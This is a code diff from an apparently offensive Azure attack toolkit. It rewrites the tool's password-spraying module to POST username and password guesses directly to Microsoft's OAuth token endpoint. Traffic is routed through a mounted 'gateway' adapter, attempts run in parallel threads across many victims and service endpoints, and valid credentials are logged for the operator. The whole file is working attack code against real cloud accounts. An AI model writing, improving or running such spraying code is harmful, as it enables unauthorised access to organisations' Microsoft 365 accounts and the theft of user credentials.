@@ -1,47 +1,52 @@
 
 
-import adal
+import adal, requests
 from sqlalchemy.sql.expression import false, true
 from vajra import db
 from sqlalchemy.sql import text
 from vajra.models import AddedVictims, StealerConfig, sprayingConfig, sprayingLogs, sprayingResult, Allusers, AttackStatus
+from concurrent.futures import ThreadPoolExecutor, as_completed
+import concurrent, threading
+from vajra.azure.attacks.functions import gateway
 
 
 class sprayingAttack():
     def spray(uuid, password, endpoint, victim):
-        try:
-            context = adal.AuthenticationContext('https://login.microsoftonline.com/common', api_version=None, proxies=None, verify_ssl=True)
-            context.acquire_token_with_username_password(endpoint, victim, password, '1b730954-1685-4b74-9bfd-dac224a7b894')
+        #context = adal.AuthenticationContext('https://login.microsoftonline.com/common', api_version=None, proxies=None, verify_ssl=True)
+        #context.acquire_token_with_username_password(endpoint, victim, password, '1b730954-1685-4b74-9bfd-dac224a7b894')
 
-            db.session.add(sprayingResult(uuid=uuid, victim=victim, password=password, errorCode="", message="", endpoint=endpoint))
-            message = f"Spraying: <br><span style=\"color:#7FFFD4\">[+] {victim} : {password}</span>" 
-            db.session.add(sprayingLogs(uuid=uuid, message=message))
-            
-            try:
+        session = requests.Session()
+        session.mount("https://login.microsoftonline.com", gateway)
+        
+        url = 'https://login.microsoftonline.com/common/oauth2/token'
+
+        # Define the data to be sent to the server
+        data = {'grant_type': 'password','client_id': '1b730954-1685-4b74-9bfd-dac224a7b894','username': victim,'password': password,'resource': endpoint}
+
+        response = session.post(url,  data=data)
+
+        if response.status_code != 400:
+            if response.status_code == 200:
+                db.session.add(sprayingResult(uuid=uuid, victim=victim, password=password, errorCode="", message="", endpoint=endpoint))
+                message = f"Spraying: <br><span style=\"color:#7FFFD4\">[+] {victim} : {password}</span>" 
+                db.session.add(sprayingLogs(uuid=uuid, message=message))
                 db.session.commit()
-            except:
-                db.session.rollback()
-            return true
+                #query = text("INSERT INTO spraying_logs (uuid, message) VALUES (:uuid, :msg)")
+                
+                return True
+            
+            error_response = response.json()
+            error_code = error_response['error_codes'][0]
+            error_description = error_response['error_description']
+            message = error_description.split("\n")[0]
+            errorLog = f"<span style=\"color:red\"><br><br>Username: {victim} <br>Password: {password} <br> Message: {message}<br></span>"
+            db.session.add(sprayingLogs(uuid=uuid, message=errorLog))
 
-        except adal.adal_error.AdalError as e:
-            try:
-                error_code = e.error_response['error_codes'][0]
-                error_description = e.error_response['error_description']
-                message = error_description.split("\n")[0]
-                if error_code != 50126:
-                    errorLog = f"<span style=\"color:red\"><br><br>Username: {victim} <br>Password: {password} <br> Message: {message}<br></span>"
-                    db.session.add(sprayingLogs(uuid=uuid, message=errorLog))
-                    db.session.commit()
+            db.session.add(sprayingResult(uuid=uuid, victim=victim, password=password, errorCode=error_code, message=message, endpoint=endpoint))
+            db.session.commit()
 
-                    db.session.add(sprayingResult(uuid=uuid, victim=victim, password=password, errorCode=error_code, message=message, endpoint=endpoint))
-                    try:
-                        db.session.commit()
-                    except:
-                        db.session.rollback()
-                    return true
+            return True
 
-            except TypeError as f:
-                print(e)
 
                 
                 
@@ -71,6 +76,7 @@ class sprayingAttack():
             ["skype4business", "https://api.skypeforbusiness.com"],
             ["o365_exchange", "https://outlook-sdf.office.com"]
             ]
+        
         victims = Allusers.query.filter_by(uuid=uuid).all()
         getconfig = sprayingConfig.query.filter_by(uuid=uuid).first()
         advanceSpray = getconfig.advanceSpray
@@ -81,29 +87,43 @@ class sprayingAttack():
             victims = AddedVictims.query.filter_by(uuid=uuid).all()
             message = "<br><span style=\"color:#7FFFD4\">[+] Custom victim Enabled</span>"
             db.session.add(sprayingLogs(uuid=uuid, message=message))
+            query = text("INSERT INTO spraying_logs (uuid, message) VALUES (:uuid, :msg)")
+            db.engine.execute(query, uuid=uuid, msg=message)
             db.session.commit()
-            
-        for victim in victims:
-            victim = victim.userPrincipalName
-            db.session.query(sprayingResult).filter_by(uuid=uuid, victim=victim).delete()
-            if "#EXT#" in victim:
-                continue
-            if advanceSpray == "checked":
-                for endpoint in endpoints:
-                    endpoint = endpoint[1]
-                    message = f"<br><span style=\"color:yellow\">[!] {victim} : {endpoint}</span>"
+
+        processes = []
+        with ThreadPoolExecutor(max_workers=10) as executor:
+            for victim in victims:
+                victim = victim.userPrincipalName
+                db.session.query(sprayingResult).filter_by(uuid=uuid, victim=victim).delete()
+                if "#EXT#" in victim:
+                    continue
+                if advanceSpray == "checked":
+                    for endpoint in endpoints:
+                        endpoint = endpoint[1]
+                        message = f"<br><span style=\"color:yellow\">[!] {victim} : {endpoint}</span>"
+                        db.session.add(sprayingLogs(uuid=uuid, message=message))
+                        db.session.commit()
+                        processes.append(executor.submit(sprayingAttack.spray, uuid, password, endpoint, victim))
+                        
+
+                if advanceSpray == "":
+                    endpoint = endpoints[1][1]
+                    message = f"<br><span style=\"color:yellow\">[!] {victim}</span>"
                     db.session.add(sprayingLogs(uuid=uuid, message=message))
                     db.session.commit()
-                    res = sprayingAttack.spray(uuid, password, endpoint, victim)
-                    if res == true:
-                        break
+                    #processes.append(executor.submit(sprayingAttack.spray, uuid, password, endpoint, victim))
+                    threading.Thread(target=sprayingAttack.spray,args=(uuid, password, endpoint, victim)).start()
 
-            if advanceSpray == "":
-                endpoint = endpoints[1][1]
-                message = f"<br><span style=\"color:yellow\">[!] {victim}</span>"
-                db.session.add(sprayingLogs(uuid=uuid, message=message))
-                db.session.commit()
-                res = sprayingAttack.spray(uuid, password, endpoint, victim)
+            for task in concurrent.futures.as_completed(processes):
+                result = task.result()
+                if result == True:
+                    # If the spraying was successful, cancel all the remaining tasks
+                    for remaining_future in processes:
+                        if not remaining_future.done():
+                            remaining_future.cancel()
+                            executor.shutdown(wait=True)
+                    break
 
 #        db.engine.execute(text("UPDATE attack_status SET spraying ='False' WHERE uuid = :uuid"), uuid=uuid)
         attack_status = AttackStatus.query.filter_by(uuid=uuid).first()
